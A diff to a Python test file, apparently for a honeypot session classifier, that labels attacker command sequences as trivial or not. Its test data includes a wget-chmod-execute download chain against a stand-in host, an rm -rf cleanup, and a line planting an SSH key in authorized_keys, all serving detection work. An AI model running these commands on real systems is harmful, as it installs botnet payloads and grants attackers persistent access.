@@ -83,8 +83,11 @@ def test_session_shape_same_for_same_script():
         ([], True),
         (["exit"], True),
         (["ls", "ls"], True),
-        (["uname -a", "exit"], False),
-        (["cd /tmp; wget <url>; chmod +x x; ./x"], False),  # one line, but long enough
+        (["uname -a", "exit"], True),  # common to unrelated botnets
+        (["uname -a", "cat /proc/cpuinfo | grep name | wc -l", "uptime", "exit"], True),
+        (['echo "ssh-rsa <key> mdrfckr" >> .ssh/authorized_keys'], False),  # writes
+        (["cd /tmp; wget http://x/a; chmod +x a; ./a"], False),  # one line, long enough
+        (["cd /tmp", "wget http://x/a", "chmod +x a", "./a", "rm -rf a"], False),
     ],
 )
 def test_trivial_shapes(commands, trivial):
